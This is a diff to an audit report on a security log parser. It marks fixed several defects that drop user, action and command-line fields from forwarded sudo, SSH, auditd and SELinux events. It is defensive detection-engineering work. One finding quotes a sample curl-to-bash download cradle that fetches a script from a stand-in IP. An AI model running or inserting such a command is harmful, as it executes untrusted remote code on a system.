@@ -239,7 +239,7 @@ visibility Private->Public -> {"parser":"gitlab","lvl":"info","msg":"Project cha
 DOWNLOAD -> {"parser":"box","lvl":"info","msg":"DOWNLOAD:  user=jane@contoso.com","action":"allow"}
 FAILED_LOGIN (source is a USER object, which does have .name) -> {"parser":"box","lvl":"warn","msg":"FAILED_LOGIN: Unknown User user=mallory@evil.test","a`
 
-### [linux-unix] Syslog-forwarded sudo loses the invoking user AND the privileged command — inner re-parse override discards the auth normalization
+### [linux-unix] ~~Syslog-forwarded sudo loses the invoking user AND the privileged command — inner re-parse override discards the auth normalization~~  **[FIXED]**
 
 - **Impact:** parseSyslog3164 DOES produce the correct auth record (AUTH_PROGRAM_RE matches 'sudo', parseAuthLog is called, syslog3164_auth is returned). The dispatch site then throws it away: server/logParsers.ts:91027-91033 re-parses the inner message and prefers ANY result whose parserUsed is not "raw" or "syslog3164". A sudo body is nothing but k=v pairs, so kv-generic always wins. The exclusion list never included "kv-generic" (nor did it consider that the outer result was already a specialised auth parse). Result: for any host forwarding auth.log over syslog — the normal enterprise deployment — sudo privilege escalation arrives as category "general" with user NULL and action NULL. Rules like `action~"sudo:"`, `category=authentication user=<x>`, and every sudo/privilege-escalation dashboard silently see zero events from forwarded hosts while working fine on locally-read files. sshd survives (its message has no k=v, see E-3164-pri-sshd-failed → syslog3164_auth) which makes the gap invisible in spot checks.
 - **Should be claimed by:** syslog3164_auth (parseSyslog3164 → parseAuthLog, server/logParsers.ts:1016)
@@ -250,7 +250,7 @@ The IDENTICAL event without the <PRI> prefix parses correctly:
 
 And the inner pa`
 
-### [linux-unix] RFC5424-forwarded Linux auth is never normalized — a failed root SSH login is field-identical to a successful publickey login
+### [linux-unix] ~~RFC5424-forwarded Linux auth is never normalized — a failed root SSH login is field-identical to a successful publickey login~~  **[FIXED]**
 
 - **Impact:** parseSyslog3164 (server/logParsers.ts:1016) has the AUTH_PROGRAM_RE → parseAuthLog hand-off; parseSyslog5424 (server/logParsers.ts:922-963) has no equivalent, and the dispatcher's inner re-parse cannot rescue it because the bare message 'Failed password for root from ...' has no syslog framing for parseAuthLog's regex to anchor on (it returns "raw", which the branch rejects). RFC5424 is what rsyslog emits with RSYSLOG_SyslogProtocol23Format and what syslog-ng's syslog() driver emits — the standard for TLS/relay forwarding. Every SSH brute-force, every successful root login, every sudo from such a host lands as category "syslog", level "info", user NULL, action NULL. Brute-force threshold rules (count of action=login_failed per user/IP), impossible-travel, and first-time-root-login detections all see nothing. This is the same shape as the confirmed parseAzureLog defect: failure and success become indistinguishable.
 - **Should be claimed by:** parseAuthLog via an AUTH_PROGRAM_RE hand-off mirroring parseSyslog3164:1016
@@ -260,7 +260,7 @@ And the inner pa`
 
 user, action and port are ALL abse`
 
-### [linux-unix] auditd EXECVE argv is never reconstructed, and the post-parse extractor files the attacker's command line into fields.userAgent
+### [linux-unix] ~~auditd EXECVE argv is never reconstructed, and the post-parse extractor files the attacker's command line into fields.userAgent~~  **[FIXED]**
 
 - **Impact:** parseAuditd (server/logParsers.ts:1151-1195) parses a0/a1/a2 into its `fields` map but emits none of them; EXECVE is the record that carries the argv, so the executed command line — the single highest-value field in Linux process telemetry — is dropped from every structured field. Worse, _extractDetectionFields' user-agent fallback (server/logParsers.ts:558-561) matches any trailing quoted token containing curl/wget/python/Mozilla, so a curl-piped-to-shell download-cradle lands in fields.userAgent. That is doubly harmful: command-line rules (`fields.commandLine contains "| bash"`, LOLBin/download-cradle detections) find nothing, and user-agent rules/UEBA UA baselines are polluted with shell commands. Detection rules cannot recover this from `message` either, since matching a shell command as a UA is what caused the misfiling in the first place.
 - **Observed:** `### execve-argv :: {"p":"auditd","cat":"process","lvl":"info","fields":{"userAgent":"curl -s http://198.51.100.9/x.sh | bash"}}
@@ -413,7 +413,7 @@ FGT-ipsec-xauth            {"p":"fortinet-fortigate","cat":"s`
 - **Observed:** `{"parser":"office365","src":"o365-sharepoint","lvl":"info","cat":"authentication","msg":"AnonymousLinkCreated by jdoe@contoso.com","user":"jdoe@contoso.com","ip":"203.0.113.44","action":"AnonymousLinkCreated"}
 Same for OneDrive: {"parser":"office365","src":"o365-onedrive","lvl":"info","cat":"cloud","msg":"FileDownloaded by jdoe@contoso.com"} — ObjectId customer-list.csv absent.`
 
-### [linux-unix] parseAuditd steals every SELinux AVC line from parseSELinuxAVC — denial verdict, comm and security contexts all dropped
+### [linux-unix] ~~parseAuditd steals every SELinux AVC line from parseSELinuxAVC — denial verdict, comm and security contexts all dropped~~  **[FIXED]**
 
 - **Impact:** Dispatch is source-ordered: parseAuditd is dispatch step 10 (gate `/^type=\w+\s+msg=audit/` at server/logParsers.ts:91145) and parseSELinuxAVC is step 230 (server/logParsers.ts:92704). Native /var/log/audit/audit.log lines start with `type=AVC msg=audit(`, so parseAuditd claims 100% of them and parseSELinuxAVC is structurally unreachable for the primary AVC source. parseAuditd emits action=undefined (no op= in an AVC record, and isExec is false so the exe fallback doesn't fire either), so `action=deny` / `action=block` rules never match an SELinux denial. Note also that a granted AVC is stamped level "warn" identically to a denial. The confining process (comm="nginx") and the target type (tcontext=...shadow_t) — the two fields any SELinux-denial rule keys on — are dropped. The `node=`-prefixed variant behaving differently proves the same event is normalized two incompatible ways depending only on transport.
 - **Should be claimed by:** selinux-avc (parseSELinuxAVC, server/logParsers.ts:41946 — dispatch step 230, line 92704)
